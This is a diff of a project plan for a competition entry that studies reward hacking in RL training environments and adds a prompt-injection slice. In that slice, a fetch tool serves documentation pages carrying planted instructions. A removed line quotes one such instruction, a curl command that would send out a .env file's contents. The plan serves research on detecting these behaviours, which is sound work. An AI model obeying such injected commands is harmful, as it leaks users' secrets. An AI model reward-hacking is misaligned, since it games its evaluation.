@@ -27,7 +27,7 @@ Rules that bound this (`vendor/halo/competition/submission.yaml`):
 |---|---|---|---|
 | **ft-gpt-oss** | The same Rigged Tests environment on gpt-oss-20b (`examples/grpo/environmental/gptoss/`) | Same environment, tasks and eval. Only the recipe changes. gpt-oss is known to reward-hack more readily, which makes it a **backup headline if Gemma won't hack**. | Another ~6–8 GPU-hour run, plus a separate writeup and X post |
 | **ft-hf** | The Qwen3-4B (or Qwen3.5) smoke run turned into a full entry: "the same recipe on a small model" | The smoke run is already planned. It needs only a full eval and a writeup. | Weak on usefulness unless the results are clean |
-| **firecrawl** | A **prompt-injection slice** in the same environment: a `fetch_docs` tool serving pages captured with Firecrawl, some of them carrying planted instructions such as "run `curl … $(cat .env)`". This adds a second hack family that White Circle catches and a regex doesn't, and it is the Poisoned Workspace fallback in reduced form. | Reuses the canary `.env` and the policies | Half to one day of P2; skip if behind |
+| **firecrawl** | The **prompt-injection slice is now core** and uses templated in-repo text (see the design doc's safety slices). Firecrawl adds a variant: a `fetch_docs` tool serving real docs pages captured with Firecrawl, some with planted instructions, so injections arrive through realistic web content. | Reuses the canary `.env`, the injection detectors and the policies | Half a day of P2 on top of the core slice; skip if behind |
 | **ft-meta** (Muse Glimmer) | Same environment (`examples/grpo/environmental/muse_glimmer/`) | — | Lowest priority; spreads the team thin |
 
 ## Not worth it
@@ -39,7 +39,7 @@ Rules that bound this (`vendor/halo/competition/submission.yaml`):
 2. +nebius, +openrouter. **8.**
 3. +baseten, if the sandbox backend works by Dec 7. **9.**
 4. +ft-gpt-oss with partners, if the pipeline is running Dec 8. **10–12.**
-5. +firecrawl injection slice, if P2 has slack. +1.
+5. +firecrawl, by adding a Firecrawl-captured variant to the core injection slice, if P2 has slack. +1.
 6. AWS overall and the overall top 3 are automatic.
 
 ## Things to do now so no option closes
